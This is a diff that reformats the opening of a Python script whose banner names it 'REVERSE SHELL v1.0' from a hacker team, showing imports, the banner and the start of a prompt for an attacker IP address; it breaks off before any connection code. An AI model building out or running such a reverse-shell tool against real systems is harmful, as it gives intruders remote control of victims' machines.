@@ -1,16 +1,24 @@
-import socket                                                         import subprocess
-import os                                                             import sys
-import time                                                           
-                                                                      def display_banner():
-    banner = """                                                      \033[1;93m
-  ╔════════════════════════════════════════════════════════╗            ║     REVERSE SHELL v1.0 - CYBER BLACK LION              ║
+import socket
+import subprocess
+import os
+import sys
+import time
+
+
+def display_banner():
+    banner = """
+\033[1;93m
+  ╔════════════════════════════════════════════════════════╗
+  ║     REVERSE SHELL v1.0 - CYBER BLACK LION              ║
   ║         LK-HACKERS SECURITY TEAM                       ║
   ║    "For Authorized Security Testing Only"              ║
   ╚════════════════════════════════════════════════════════╝
 \033[0m
-    """                                                                   print(banner)
+    """
+    print(banner)
 
-                                                                      def get_target():
+
+def get_target():
     print("\033[1;36m[+] Enter Attacker IP Address: \033[0m", end="")
     ip = input().strip()
     if not ip:
